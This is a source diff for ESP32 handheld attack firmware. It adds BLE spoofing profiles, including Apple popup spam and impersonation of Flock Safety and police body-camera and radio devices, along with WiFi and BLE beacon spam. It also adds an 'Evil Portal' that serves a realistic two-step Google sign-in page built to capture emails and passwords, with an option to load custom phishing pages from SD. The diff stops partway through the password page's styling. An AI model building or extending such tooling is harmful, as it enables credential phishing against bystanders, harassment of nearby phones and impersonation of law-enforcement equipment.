@@ -27,6 +27,7 @@
 #include <SD.h>
 #include "knob_text.h"
 #include "storage.h"
+#include "settings.h"
 #include <esp_wifi.h>
 
 namespace {
@@ -73,7 +74,7 @@ const char *YESNO[]       = {"No", "Yes"};
 
 // ---- parameter tables ----
 const Param P_BEACON[]   = {{"Networks", 1, 64, 4, 24, "", nullptr, 0},
-                            {"Interval", 20, 500, 10, 100, "ms", nullptr, 0},
+                            {"Interval", 20, 500, 10, 50, "ms", nullptr, 0},
                             {"Mode", 0, 2, 1, 0, "", CH(BEACON_MODE)}};
 const Param P_RICK[]     = {{"Interval", 20, 500, 10, 100, "ms", nullptr, 0}};
 const Param P_DEAUTH[]   = {{"Burst", 1, 64, 1, 8, "pkt", nullptr, 0},
@@ -104,28 +105,64 @@ const Param P_BTALL[]    = {{"Interval", 20, 500, 10, 40, "ms", nullptr, 0}};
 // iOS reacts to; Galaxy/Fast Pair/Swift Pair cover Android and Windows).
 enum SpoofKind : uint8_t {
   SPOOF_NEARBY, SPOOF_APPLE, SPOOF_APPLETV, SPOOF_SAMSUNG, SPOOF_SWIFT,
-  SPOOF_FASTPAIR, SPOOF_NAME, SPOOF_AIRTAG
+  SPOOF_FASTPAIR, SPOOF_NAME, SPOOF_AIRTAG, SPOOF_FLOCK, SPOOF_POLICE
 };
 struct SpoofProfile { const char *name; SpoofKind kind; uint32_t model; };
 static const SpoofProfile SPOOF_PROFILES[] = {
-    {"AirPods Pro",       SPOOF_APPLE,    0x0e},
-    {"AirPods Gen2",      SPOOF_APPLE,    0x0f},
-    {"AirPods Gen3",      SPOOF_APPLE,    0x13},
-    {"AirPods Max",       SPOOF_APPLE,    0x0a},
-    {"Beats Studio Pro",  SPOOF_APPLE,    0x17},
-    {"Apple TV Setup",    SPOOF_APPLETV,  0x01},
-    {"Apple TV Pair",     SPOOF_APPLETV,  0x06},
-    {"Apple TV New User", SPOOF_APPLETV,  0x20},
-    {"HomePod Setup",     SPOOF_APPLETV,  0x0b},
-    {"Galaxy Buds2",      SPOOF_SAMSUNG,  0x04},
-    {"Galaxy Watch",      SPOOF_SAMSUNG,  0x06},
-    {"Surface Buds",      SPOOF_SWIFT,    0},
-    {"Xbox Controller",   SPOOF_SWIFT,    1},
-    {"Pixel Buds A",      SPOOF_FASTPAIR, 0x8B66AB},
-    {"Galaxy S23 Ultra",  SPOOF_FASTPAIR, 0x0577B1},
-    {"Sony XM5",          SPOOF_FASTPAIR, 0x0E30C3},
-    {"AirTag",            SPOOF_AIRTAG,   0x0055},
-    {"AirTag Alt",        SPOOF_AIRTAG,   0x0030},
+    // Apple audio popups (AirPods / Beats)
+    {"AirPods",              SPOOF_APPLE,    0x02},
+    {"AirPods Gen2",         SPOOF_APPLE,    0x0f},
+    {"AirPods Gen3",         SPOOF_APPLE,    0x13},
+    {"AirPods Pro",          SPOOF_APPLE,    0x0e},
+    {"AirPods Pro 2",        SPOOF_APPLE,    0x14},
+    {"AirPods Max",          SPOOF_APPLE,    0x0a},
+    {"PowerBeats",           SPOOF_APPLE,    0x03},
+    {"PowerBeats Pro",       SPOOF_APPLE,    0x0b},
+    {"Beats Solo Pro",       SPOOF_APPLE,    0x0c},
+    {"Beats Studio 3",       SPOOF_APPLE,    0x09},
+    {"Beats Studio Pro",     SPOOF_APPLE,    0x17},
+    {"Beats Fit Pro",        SPOOF_APPLE,    0x12},
+    {"Beats Studio Buds",    SPOOF_APPLE,    0x11},
+    {"Beats Flex",           SPOOF_APPLE,    0x10},
+    {"Beats Solo 3",         SPOOF_APPLE,    0x06},
+    {"Beats X",              SPOOF_APPLE,    0x05},
+    {"Beats Studio Buds+",   SPOOF_APPLE,    0x16},
+    // Apple TV / HomePod / iPhone proximity-setup prompts (long range)
+    {"Apple TV Setup",       SPOOF_APPLETV,  0x01},
+    {"Apple TV Pair",        SPOOF_APPLETV,  0x06},
+    {"Apple TV New User",    SPOOF_APPLETV,  0x20},
+    {"Apple TV AppleID",     SPOOF_APPLETV,  0x2b},
+    {"Apple TV Audio",       SPOOF_APPLETV,  0xc0},
+    {"Apple TV Homekit",     SPOOF_APPLETV,  0x0d},
+    {"Apple TV Keyboard",    SPOOF_APPLETV,  0x13},
+    {"Apple TV Network",     SPOOF_APPLETV,  0x27},
+    {"HomePod Setup",        SPOOF_APPLETV,  0x0b},
+    {"Setup New iPhone",     SPOOF_APPLETV,  0x09},
+    {"Transfer Number",      SPOOF_APPLETV,  0x02},
+    {"TV Color Balance",     SPOOF_APPLETV,  0x1e},
+    // Samsung / Windows / Android
+    {"Galaxy Buds2",         SPOOF_SAMSUNG,  0x04},
+    {"Galaxy Watch",         SPOOF_SAMSUNG,  0x06},
+    {"Surface Buds",         SPOOF_SWIFT,    0},
+    {"Xbox Controller",      SPOOF_SWIFT,    1},
+    {"Pixel Buds A",         SPOOF_FASTPAIR, 0x8B66AB},
+    {"Galaxy S23 Ultra",     SPOOF_FASTPAIR, 0x0577B1},
+    {"Sony XM5",             SPOOF_FASTPAIR, 0x0E30C3},
+    {"AirTag",               SPOOF_AIRTAG,   0x0055},
+    {"AirTag Alt",           SPOOF_AIRTAG,   0x0030},
+    // Flock Safety surveillance gear (flock-you datasets)
+    {"Flock FS Ext Battery", SPOOF_FLOCK,    0},
+    {"Flock Penguin",        SPOOF_FLOCK,    1},
+    {"Flock Penguin serial", SPOOF_FLOCK,    2},
+    {"Flock Raven",          SPOOF_FLOCK,    3},
+    // Police gear (IEEE OUI / Bluetooth SIG company ids)
+    {"Axon Body 3",          SPOOF_POLICE,   0},
+    {"Axon Body 4",          SPOOF_POLICE,   1},
+    {"Axon Fleet 3",         SPOOF_POLICE,   2},
+    {"Digital Ally cam",     SPOOF_POLICE,   3},
+    {"Motorola APX radio",   SPOOF_POLICE,   4},
+    {"Sierra Wireless router", SPOOF_POLICE, 5},
+    {"Cradlepoint router",   SPOOF_POLICE,   6},
 };
 constexpr int SPOOF_N = sizeof(SPOOF_PROFILES) / sizeof(SPOOF_PROFILES[0]);
 
@@ -222,7 +259,7 @@ const Spec SPECS[] = {
 // ------------------------------------------------------------------ state
 // Flow (modelled on Marauder / ESP32-DIV: scan -> tag targets -> run log):
 //   Overview -> Select targets (multi-tag) -> Configure -> Run (live log)
-enum class Stage : uint8_t { Overview, Pick, Config, Text, Channels, Run };
+enum class Stage : uint8_t { Overview, Pick, Config, Text, Channels, HtmlPick, Run };
 
 int activeIdx = -1;
 const Spec *spec = nullptr;
@@ -260,6 +297,8 @@ uint8_t beaconMac[6] = {0x02, 0x53, 0x42, 0x00, 0x00, 0x01};
 bool wifiUp = false;
 bool spoofPick = false;                 // BLE spoofer: device list screen
 char lastSpoofName[40] = {};            // last one-shot send, shown on screen
+int lastSpoofIdx = -1;                  // entry sent last (for the x2/x3 counter)
+int lastSpoofCount = 0;
 
 // Karma: the promiscuous callback only copies; the UI loop sends responses.
 struct ProbeHit { char ssid[33]; uint8_t channel; uint8_t sta[6]; };
@@ -276,6 +315,12 @@ char portalPass[40] = {};
 uint32_t portalCapturedAt = 0;
 int portalCaptureCount = 0;
 char portalCustomHtml[4096] = {};
+char portalEmail[40] = {};      // email typed on the Google step-1 screen
+int portalStep = 0;             // Google flow: 0 = email page, 1 = password page
+constexpr int PORTAL_HTML_MAX = 24;
+char portalHtmlFiles[PORTAL_HTML_MAX][48];  // *.html files found in /wifi/html
+int portalHtmlFileCount = 0;
+char portalHtmlChosen[48] = {};              // file picked for "Custom SD"
 KnobText portalText;
 bool liveAttack(); // forward: the Jammer attack owns the only TX path
 bool wifiStart();  // defined with the WiFi attack helpers
@@ -295,9 +340,11 @@ uint32_t runAt = 0, lastEvt = 0, pulseAt = 0, animAt = 0;
 int dots = 0;
 
 int tgtRows() { return spec->target != Tgt::None ? 1 : 0; }
+int paramFind(const char *sub, int deflt); // defined below (needs vals)
 int chanRowIndex(); // channel-picker row, defined after paramFind (needs vals)
 int configRows() {
-  return tgtRows() + spec->nparams + (activeIdx == 5 ? 1 : 0) +
+  const int portalRows = activeIdx == 5 ? (paramFind("Page", 0) == 4 ? 2 : 1) : 0;
+  return tgtRows() + spec->nparams + portalRows +
          (chanRowIndex() >= 0 ? 1 : 0) + 1;
 }
 
@@ -495,11 +542,11 @@ void nrfPickRow(int i, kit::Row &r) {
 void spoofRow(int i, kit::Row &r) {
   static const char *KIND[] = {"Apple popup", "Apple TV / HomePod", "Galaxy / Samsung",
                                 "Windows Swift Pair", "Android Fast Pair", "Name advert",
-                                "AirTag (Find My)"};
+                                "AirTag (Find My)", "Flock Safety gear", "Police gear"};
   const SpoofProfile &p = SPOOF_PROFILES[i];
   const int k = (int)p.kind - 1;
   r.label = p.name;
-  r.sub = (k >= 0 && k < 6) ? KIND[k] : "";
+  r.sub = (k >= 0 && k < (int)(sizeof KIND / sizeof KIND[0])) ? KIND[k] : "";
   r.trail = kit::TR_CHEVRON;
 }
 
@@ -513,11 +560,15 @@ int pickCount() {
 
 void drawPick() {
   if (spoofPick) {
-    // Show the last send in the header subtitle so it never overlaps a row.
-    char sub[40];
-    if (lastSpoofName[0]) snprintf(sub, sizeof sub, "%s", lastSpoofName);
-    else snprintf(sub, sizeof sub, "One shot  /  v2 device list");
-    kit::header("Send device", sub);
+    // Last send is drawn in green as the header subtitle ("sent AirPods Pro
+    // x3") so repeated clicks of the same entry stand out at a glance.
+    kit::header("Send device", lastSpoofName[0] ? nullptr : "One shot  /  pick a device");
+    if (lastSpoofName[0]) {
+      char buf[48];
+      const uint16_t green = hex(settings.mode == MODE_LIGHT ? 0x007A41 : 0x45EF91);
+      rd::text(kit::fSmall(), 16, 72,
+               kit::fit(kit::fSmall(), lastSpoofName, rd::W - 32, buf, sizeof buf), green);
+    }
     sel = clampi(sel, 0, SPOOF_N - 1);
     kit::list(sel, top, SPOOF_N, spoofRow);
     kit::footer("move", "send", true);
@@ -607,6 +658,12 @@ void configRow(int i, kit::Row &r) {
     r.trail = kit::TR_CHEVRON;
     return;
   }
+  if (activeIdx == 5 && paramFind("Page", 0) == 4 && k == spec->nparams + 1) {
+    r.label = "HTML file";
+    r.value = portalHtmlChosen[0] ? portalHtmlChosen : "Choose...";
+    r.trail = kit::TR_CHEVRON;
+    return;
+  }
   r.label = liveAttack() ? "Start" : "Start preview";
   r.trail = kit::TR_CHEVRON;
 }
@@ -618,6 +675,27 @@ void drawConfig() {
   kit::list(sel, top, rc, configRow);
   if (editing) kit::footer("adjust", "set", true);
   else kit::footer("move", "select", true);
+}
+
+// Evil Portal "Custom SD" file picker: lists the .html files in /wifi/html.
+void htmlPickRow(int i, kit::Row &r) {
+  r.label = portalHtmlFiles[i];
+  r.sub = "Custom portal page";
+  r.trail = (!strcmp(portalHtmlFiles[i], portalHtmlChosen)) ? kit::TR_CHECK : kit::TR_CHEVRON;
+}
+
+void drawHtmlPick() {
+  kit::header("HTML file", portalHtmlChosen[0] ? portalHtmlChosen : "Pick a page from /wifi/html");
+  if (!portalHtmlFileCount) {
+    kit::message(ICON_FOLDER, "No HTML files",
+                 storageInfo().mounted ? "Put .html files in /wifi/html" : "No SD card",
+                 kit::accent());
+    kit::footer(nullptr, nullptr, true);
+    return;
+  }
+  sel = clampi(sel, 0, portalHtmlFileCount - 1);
+  kit::list(sel, top, portalHtmlFileCount, htmlPickRow);
+  kit::footer("move", "choose", true);
 }
 
 // Channel grid: 9 x 14 cells = the 126 nRF24 channels (2400 + n MHz).
@@ -926,6 +1004,37 @@ constexpr int RICK_N = sizeof(RICK_SSIDS) / sizeof(RICK_SSIDS[0]);
 
 const char *fakeSsid(int i) { return FAKE_SSIDS[(unsigned)i % FAKE_N]; }
 
+// WiFi beacon spam, ported from Skull Breaker v1's BeaconSpam.cpp: the funny
+// SSID list with random suffixes, SSIDs padded to 32 bytes with spaces, five
+// copies of each SSID on the same channel, and a 1 -> 6 -> 11 channel cycle
+// every 2 s. (v1 kept the same packet bytes; the channel epoch + copies are
+// what made the fake networks show up reliably.)
+static const char *V1_SSIDS[] = {
+    "Mom Use This One", "Abraham Linksys", "Benjamin FrankLAN", "Martin Router King",
+    "John Wilkes Bluetooth", "Pretty Fly for a Wi-Fi", "Bill Wi the Science Fi",
+    "I Believe Wi Can Fi", "Tell My Wi-Fi Love Her", "No More Mister Wi-Fi",
+    "LAN Solo", "The LAN Before Time", "Silence of the LANs", "House LANister",
+    "Winternet Is Coming", "Ping's Landing", "The Ping in the North",
+    "This LAN Is My LAN", "Get Off My LAN", "The Promised LAN", "The LAN Down Under",
+    "FBI Surveillance Van", "Area 51 Relay Site", "Drive-By Wi-Fi", "Planet Express",
+    "Wu Tang LAN", "Darude LANstorm", "Never Gonna Give You Up",
+    "Hide Yo Kids Hide Yo WiFi", "Loading", "Searching", "VIRUS.EXE",
+    "Virus-Infected Wi-Fi", "Starbucks Wi-Fi", "Text for Password",
+    "Yell for Password", "The Password Is 1234", "Free Public Wi-Fi",
+    "No Free Wi-Fi Here", "Get Your Own Damn Wi-Fi", "It Hurts When IP",
+    "Dora the Explorer", "404 Wi-Fi Unavailable", "Porque-Fi", "Titanic Syncing",
+    "Wi-Fi Please Ignore", "Drop It Like Hotspot", "Life in the Fast LAN",
+    "The Creep Next Door", "Ye Olde Internet"};
+constexpr int V1_SSID_N = sizeof(V1_SSIDS) / sizeof(V1_SSIDS[0]);
+static const char *V1_SUFFIX[] = {"", " 2", " 3", " 5G", " Pro", " Plus", " Ext",
+                                  " Guest", " VIP", " Secure", " 5G", " Max", " Ultra",
+                                  " Prime"};
+constexpr int V1_SUFFIX_N = sizeof(V1_SUFFIX) / sizeof(V1_SUFFIX[0]);
+int beaconChanIdx = 0;     // channel cycle 1 -> 6 -> 11
+uint32_t beaconChanAt = 0; // last channel change
+int beaconSsidPos = 0;     // walks V1_SSIDS
+int beaconSsidNum = 1;     // MAC last byte, like v1's ssidNum
+
 bool wifiStart() {
   if (wifiUp) return true;
   if (!wifiTx::beginSta()) { pushLog("!WiFi TX failed"); return false; }
@@ -944,21 +1053,42 @@ bool sendBeaconAt(const char *ssid, const uint8_t bssid[6], uint8_t ch, bool rsn
 
 void beaconBurst(int count, bool rickroll, bool cloneNearby) {
   if (!wifiStart()) return;
+  // v1 channel epoch: park on 1, then 6, then 11 for 2 s each so a scanner
+  // sitting on any of the three common channels hears the beacons.
+  const uint32_t now = millis();
+  if (!beaconChanAt || now - beaconChanAt >= 2000) {
+    static const uint8_t CH[3] = {1, 6, 11};
+    beaconChanAt = now;
+    wifiTx::setChannel(CH[beaconChanIdx]);
+    beaconChanIdx = (beaconChanIdx + 1) % 3;
+  }
+  const uint8_t ch = wifiTx::channel();
+  char ssid[33];
   for (int i = 0; i < count; ++i) {
-    char ssid[33];
+    int len = 0;
     if (cloneNearby && wifiApCount()) {
       const WifiAp &a = wifiAp((unsigned)(atkStep + i) % wifiApCount());
-      snprintf(ssid, sizeof ssid, "%s", a.ssid[0] ? a.ssid : "Hidden");
+      len = snprintf(ssid, sizeof ssid, "%s", a.ssid[0] ? a.ssid : "Hidden");
+    } else if (rickroll) {
+      len = snprintf(ssid, sizeof ssid, "%s", RICK_SSIDS[(atkStep + i) % RICK_N]);
     } else {
-      snprintf(ssid, sizeof ssid, "%s", rickroll ? RICK_SSIDS[(atkStep + i) % RICK_N]
-                                                 : fakeSsid(atkStep + i));
+      // v1: walk the funny-name list, add a random suffix, pad to 32 bytes
+      const char *base = V1_SSIDS[beaconSsidPos % V1_SSID_N];
+      ++beaconSsidPos;
+      len = snprintf(ssid, sizeof ssid, "%s%s", base,
+                     V1_SUFFIX[esp_random() % V1_SUFFIX_N]);
+      if (len > 32) len = (int)strnlen(base, 32);
     }
+    if (len > 32) len = 32;
+    for (int k = len; k < 32; ++k) ssid[k] = ' ';   // v1 appendSpaces
+    ssid[32] = 0;
     wifiTx::randomMac(beaconMac);
-    const uint8_t ch = (uint8_t)(1 + (esp_random() % 11));
-    sendBeaconAt(ssid, beaconMac, ch, true);
+    beaconMac[5] = (uint8_t)beaconSsidNum++;        // v1 ssidNum cycling
+    // v1 packetsPerSSID = 5: repeat the same SSID on this channel.
+    for (int c = 0; c < 5; ++c) sendBeaconAt(ssid, beaconMac, ch, true);
   }
   char line[64];
-  snprintf(line, sizeof line, "beacon x%d ch%d", count, wifiTx::channel());
+  snprintf(line, sizeof line, "beacon x%d ch%u e%d", count, ch, wifiTx::lastError());
   pushLog(line);
   atkStep += count;
 }
@@ -1041,9 +1171,23 @@ static const uint8_t APPLE_AUDIO[] = {
   0x02, 0x03, 0x05, 0x06, 0x09, 0x0a, 0x0b, 0x0c, 0x0e, 0x0f,
   0x10, 0x11, 0x12, 0x13, 0x14, 0x16, 0x17, 0x24, 0x25, 0x26,
   0x2e, 0x2f};
+// Longer-range "proximity setup" prompts (0x0F 0x05 0xC1 <model>, the format
+// AppleJuice / v2 use): Apple TV, HomePod, iPhone transfer and TV colour
+// balance popups. These surface from much further than the headphone audio ads.
 static const uint8_t APPLE_SETUP[] = {
-  0x01, 0x02, 0x05, 0x06, 0x09, 0x0b, 0x0d, 0x13, 0x19, 0x1e,
-  0x20, 0x21, 0x24, 0x27, 0x2b, 0x2f, 0xc0};
+  0x01,  // Apple TV setup
+  0x06,  // Apple TV pair
+  0x20,  // Apple TV new user
+  0x2b,  // Apple TV Apple ID
+  0xc0,  // Apple TV wireless audio sync
+  0x0d,  // Apple TV HomeKit
+  0x13,  // Apple TV keyboard
+  0x27,  // Apple TV connecting to network
+  0x0b,  // HomePod setup
+  0x09,  // Setup new iPhone
+  0x02,  // Transfer number
+  0x1e,  // TV colour balance
+  0x05, 0x19, 0x21, 0x24, 0x2f};
 constexpr int APPLE_AUDIO_N = sizeof(APPLE_AUDIO) / sizeof(APPLE_AUDIO[0]);
 constexpr int APPLE_SETUP_N = sizeof(APPLE_SETUP) / sizeof(APPLE_SETUP[0]);
 
@@ -1126,7 +1270,9 @@ static const char *SPAM_NAMES[] = {
     "JBL Flip 6", "Galaxy Buds2", "AirPods Pro", "Sony WH-1000XM5", "Tile Mate",
     "Mi Band 8", "Pixel Buds", "Bose QC45", "Soundcore 3", "Anker Buds",
     "Xbox Controller", "Surface Buds", "Echo Buds", "Fire TV Stick", "Roku Speaker",
-    "Logitech MX", "Keychron K3", "Hue Bulb", "Ring Doorbell", "Marshall Emberton"};
+    "Logitech MX", "Keychron K3", "Hue Bulb", "Ring Doorbell", "Marshall Emberton",
+    "iPhone", "iPad", "MacBook", "Watch", "Galaxy", "Pixel", "Surface", "Echo",
+    "Fire TV", "PS5", "Smart TV", "Ring", "Nest", "Hue Bridge", "Sonos"};
 constexpr int SPAM_NAME_N = sizeof(SPAM_NAMES) / sizeof(SPAM_NAMES[0]);
 char lastSpamName[30] = {};
 
@@ -1167,15 +1313,59 @@ uint8_t buildSamsungBuds(uint8_t *out, uint8_t variant) {
   return 27;
 }
 
+// BLE beacon spam: the three iOS-visible strategies from v1/v2. Windows lists
+// any named advertiser, but iOS only lists a device under Settings > Bluetooth
+// when the scan response carries a standard GATT service UUID (Battery / Device
+// Info / ...) or the advert is an Apple iBeacon.
+//   strat 0: named connectable + random manufacturer data; scan rsp = a GATT
+//            service UUID fed back with the name.
+//   strat 1: Heart Rate service in the advert itself; scan rsp = name + UUID.
+//   strat 2: iBeacon (Apple 0x4C00, type 0x02 0x15), non-connectable.
+bool beaconSpamConnectable(int idx) { return (idx % 3) != 2; }
+
 uint8_t buildBeaconSpam(uint8_t *out, int idx) {
-  (void)idx;
+  static const uint16_t HR = 0x180D;
+  const int strat = idx % 3;
+  if (strat == 2) {
+    out[0] = 0x1a; out[1] = 0xff; out[2] = 0x4c; out[3] = 0x00;
+    out[4] = 0x02; out[5] = 0x15;                         // iBeacon
+    for (int i = 6; i < 24; ++i) out[i] = (uint8_t)esp_random(); // UUID + major/minor
+    out[24] = 0xc5;                                       // -59 dBm
+    snprintf(lastSpamName, sizeof lastSpamName, "iBeacon");
+    return 26;
+  }
   const char *base = SPAM_NAMES[esp_random() % SPAM_NAME_N];
-  if (esp_random() & 1)
-    snprintf(lastSpamName, sizeof lastSpamName, "%s %02X", base,
-             (unsigned)(esp_random() & 0xff));
-  else
-    snprintf(lastSpamName, sizeof lastSpamName, "%s", base);
-  return buildNamedAdv(out, lastSpamName);
+  snprintf(lastSpamName, sizeof lastSpamName, "%s %02X", base, (unsigned)(esp_random() & 0xff));
+  int p = 0;
+  out[p++] = 0x02; out[p++] = 0x01; out[p++] = 0x06;      // flags
+  const int n = (int)strnlen(lastSpamName, 20);            // keeps the advert <= 31
+  out[p++] = (uint8_t)(n + 1); out[p++] = 0x09;            // complete local name
+  memcpy(out + p, lastSpamName, n); p += n;
+  if (strat == 0) {
+    const uint16_t vendor = (uint16_t)(esp_random() % 0x06E2);
+    out[p++] = 0x05; out[p++] = 0xff;                      // mfr data: 4 bytes
+    out[p++] = (uint8_t)(vendor & 0xFF); out[p++] = (uint8_t)(vendor >> 8);
+    out[p++] = (uint8_t)esp_random(); out[p++] = (uint8_t)esp_random();
+  } else {
+    out[p++] = 0x03; out[p++] = 0x03;                      // complete 16-bit UUIDs
+    out[p++] = (uint8_t)(HR & 0xFF); out[p++] = (uint8_t)(HR >> 8);
+  }
+  return (uint8_t)p;
+}
+
+// Scan response for strategy idx: the name plus one standard GATT service UUID
+// (Battery 180F, Device Info 180A, ...) - this is what makes iOS list it.
+uint8_t buildBeaconSpamScan(uint8_t *scan, int idx) {
+  static const uint16_t SVC[] = {0x180F, 0x180A, 0x1800, 0x1801, 0x180D, 0x1810, 0x181C};
+  if (idx % 3 == 2) return 0;                              // iBeacon has no scan rsp
+  const uint16_t svc = SVC[esp_random() % (sizeof SVC / sizeof SVC[0])];
+  int p = 0;
+  const int n = (int)strnlen(lastSpamName, 20);
+  scan[p++] = (uint8_t)(n + 1); scan[p++] = 0x09;
+  memcpy(scan + p, lastSpamName, n); p += n;
+  scan[p++] = 0x03; scan[p++] = 0x03;
+  scan[p++] = (uint8_t)(svc & 0xFF); scan[p++] = (uint8_t)(svc >> 8);
+  return (uint8_t)p;
 }
 
 uint8_t buildNameAdv(uint8_t *out, const char *name) {
@@ -1195,6 +1385,26 @@ bool bleBurst(const uint8_t *data, uint8_t len, bool connectable, uint16_t inter
   if (addrOverride) memcpy(addr, addrOverride, 6); else wifiTx::randomMac(addr);
   const uint16_t advMs = interval < 20 ? 20 : 20;
   if (!bleAdvStart(data, len, addr, connectable, advMs)) {
+    pushLog("!BLE adv failed");
+    return false;
+  }
+  char line[42];
+  snprintf(line, sizeof line, "adv %02X:%02X:%02X %s", addr[0], addr[1], addr[2],
+           connectable ? "conn" : "nonconn");
+  pushLog(line);
+  ++sentCount;
+  return true;
+}
+
+// Advertising burst with an optional scan response (BLE beacon spam).
+bool bleBurstScan(const uint8_t *adv, uint8_t advLen, const uint8_t *scan, uint8_t scanLen,
+                  bool connectable, uint16_t interval) {
+  (void)interval;
+  if (!bleHostStart()) { pushLog("!BLE host failed"); return false; }
+  bleAdvStop();
+  uint8_t addr[6];
+  wifiTx::randomMac(addr);
+  if (!bleAdvStartScan(adv, advLen, scan, scanLen, addr, connectable, 20)) {
     pushLog("!BLE adv failed");
     return false;
   }
@@ -1252,57 +1462,203 @@ void tickKarma() {
 }
 
 // ---- Evil portal --------------------------------------------------------
-const char *portalTemplate(int page) {
-  static const char *GOOGLE =
-    "<!doctype html><meta name=viewport content='width=device-width'>"
-    "<style>body{font-family:Arial;background:#f5f5f5;margin:0}.c{max-width:380px;margin:12vh auto;background:#fff;"
-    "padding:28px;border-radius:8px;box-shadow:0 2px 10px #0002}h1{color:#4285f4;font-size:26px}input{width:100%;"
-    "padding:12px;margin:7px 0;border:1px solid #bbb;border-radius:4px;box-sizing:border-box}button{width:100%;"
-    "padding:12px;background:#4285f4;color:#fff;border:0;border-radius:4px;font-size:16px}</style>"
-    "<div class=c><h1>Google</h1><p>Sign in to continue</p><form method=post>"
-    "<input name=email placeholder=Email><input name=password type=password placeholder=Password>"
-    "<button>Next</button></form></div>";
-  static const char *STARBUCKS =
-    "<!doctype html><meta name=viewport content='width=device-width'>"
-    "<style>body{font-family:Arial;background:#f7f7f7;margin:0}.c{max-width:380px;margin:10vh auto;background:#fff;"
-    "padding:28px;border-radius:8px;box-shadow:0 2px 10px #0002}h1{color:#00704a}input{width:100%;padding:12px;"
-    "margin:7px 0;border:1px solid #bbb;border-radius:4px;box-sizing:border-box}button{width:100%;padding:12px;"
-    "background:#00704a;color:#fff;border:0;border-radius:24px;font-size:16px}</style>"
-    "<div class=c><h1>Starbucks WiFi</h1><p>Sign in to enjoy free WiFi</p><form method=post>"
-    "<input name=email placeholder=Email><input name=password type=password placeholder=Password>"
-    "<button>Connect</button></form></div>";
-  static const char *ROUTER =
-    "<!doctype html><meta name=viewport content='width=device-width'>"
-    "<style>body{font-family:Arial;background:#111;color:#eee;margin:0}.c{max-width:380px;margin:10vh auto;"
-    "background:#222;padding:28px;border-radius:8px}input{width:100%;padding:12px;margin:7px 0;border-radius:4px;"
-    "border:1px solid #555;box-sizing:border-box}button{width:100%;padding:12px;background:#0a84ff;color:#fff;"
-    "border:0;border-radius:4px;font-size:16px}</style><div class=c><h2>Router Login</h2>"
-    "<form method=post><input name=username placeholder=Username><input name=password type=password placeholder=Password>"
-    "<button>Login</button></form></div>";
-  static const char *FREE =
-    "<!doctype html><meta name=viewport content='width=device-width'>"
-    "<style>body{font-family:Arial;background:#eef4ff;margin:0}.c{max-width:380px;margin:12vh auto;background:#fff;"
-    "padding:28px;border-radius:10px;box-shadow:0 2px 10px #0002}h1{color:#1769aa}input{width:100%;padding:12px;"
-    "margin:7px 0;border:1px solid #bbb;border-radius:4px;box-sizing:border-box}button{width:100%;padding:12px;"
-    "background:#1769aa;color:#fff;border:0;border-radius:4px;font-size:16px}</style>"
-    "<div class=c><h1>Free WiFi</h1><p>Sign in to continue.</p><form method=post>"
-    "<input name=email placeholder=Email><input name=password type=password placeholder=Password>"
-    "<button>Connect</button></form></div>";
-  if (page == 0) return GOOGLE;
-  if (page == 1) return STARBUCKS;
-  if (page == 2) return ROUTER;
-  if (page == 3) return FREE;
-  return portalCustomHtml[0] ? portalCustomHtml : FREE;
+// Built-in pages. Google is a two-step sign-in: the email page, then a password
+// page that shows the email that was entered. {{email}} in any page (built-in
+// or custom SD file) is replaced with the last email captured.
+const char PORTAL_GOOGLE_EMAIL[] = R"HTML(<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Sign in - Google Accounts</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;background:#fff;color:#202124;font-family:Arial,Helvetica,sans-serif}
+.wrap{max-width:400px;margin:0 auto;padding:40px 24px}
+.logo{font-size:26px;font-weight:700;letter-spacing:-1px;margin:0 0 18px}
+.logo i{font-style:normal}
+.logo span:nth-child(1),.logo span:nth-child(4){color:#4285F4}
+.logo span:nth-child(2),.logo span:nth-child(6){color:#EA4335}
+.logo span:nth-child(3){color:#FBBC05}.logo span:nth-child(5){color:#34A853}
+h1{font-size:24px;font-weight:400;margin:0 0 8px}
+.sub{margin:0 0 26px;font-size:15px}
+input{width:100%;font-size:16px;padding:13px 14px;border:1px solid #dadce0;border-radius:4px;outline:none}
+input:focus{border:2px solid #1a73e8;padding:12px 13px}
+.link{color:#1a73e8;font-size:14px;text-decoration:none;display:inline-block;margin:14px 0 0}
+.note{font-size:13px;color:#5f6368;line-height:1.5;margin:24px 0 22px}
+.ilink{color:#1a73e8;text-decoration:none}
+.row{display:flex;justify-content:space-between;align-items:center}
+.text{background:none;border:0;color:#1a73e8;font-size:14px;font-weight:600;padding:8px 4px}
+.primary{background:#1a73e8;color:#fff;border:0;border-radius:4px;font-size:15px;font-weight:600;padding:11px 26px}
+</style></head><body><div class="wrap">
+<div class="logo"><span>G</span><span>o</span><span>o</span><span>g</span><span>l</span><span>e</span></div>
+<h1>Sign in</h1><p class="sub">Use your Google Account</p>
+<form method="post" action="/">
+<input name="email" type="email" placeholder="Email or phone" autocomplete="username" autocapitalize="none" required autofocus>
+<a class="link" href="#">Forgot email?</a>
+<p class="note">Not your computer? Use Guest mode to sign in privately. <a class="ilink" href="#">Learn more</a></p>
+<div class="row"><button class="text" type="button">Create account</button><button class="primary" type="submit">Next</button></div>
+</form></div></body></html>
+)HTML";
+
+const char PORTAL_GOOGLE_PASS[] = R"HTML(<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Sign in - Google Accounts</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;background:#fff;color:#202124;font-family:Arial,Helvetica,sans-serif}
+.wrap{max-width:400px;margin:0 auto;padding:40px 24px}
+.logo{font-size:26px;font-weight:700;letter-spacing:-1px;margin:0 0 18px}
+.logo span:nth-child(1),.logo span:nth-child(4){color:#4285F4}
+.logo span:nth-child(2),.logo span:nth-child(6){color:#EA4335}
+.logo span:nth-child(3){color:#FBBC05}.logo span:nth-child(5){color:#34A853}
+h1{font-size:24px;font-weight:400;margin:0 0 16px}
+.chip{display:inline-flex;align-items:center;gap:9px;border:1px solid #dadce0;border-radius:24px;
+padding:6px 16px 6px 6px;font-size:14px;color:#3c4043;margin:0 0 24px}
+.av{width:26px;height:26px;border-radius:50%;background:#1a73e8;color:#fff;text-align:center;
+line-height:26px;font-size:13px;font-weight:700}
+input[type=password],input[type=text]{width:100%;font-size:16px;padding:13px 14px;border:1px solid #dadce0;
+border-radius:4px;outline:none}
+input:focus{border:2px solid #1a73e8;padding:12px 13px}
+.show{display:flex;align-items:center;gap:8px;font-size:14px;color:#202124;margin:14px 0 20px}
+.show input{width:16px;height:16px;padding:0;margin:0}
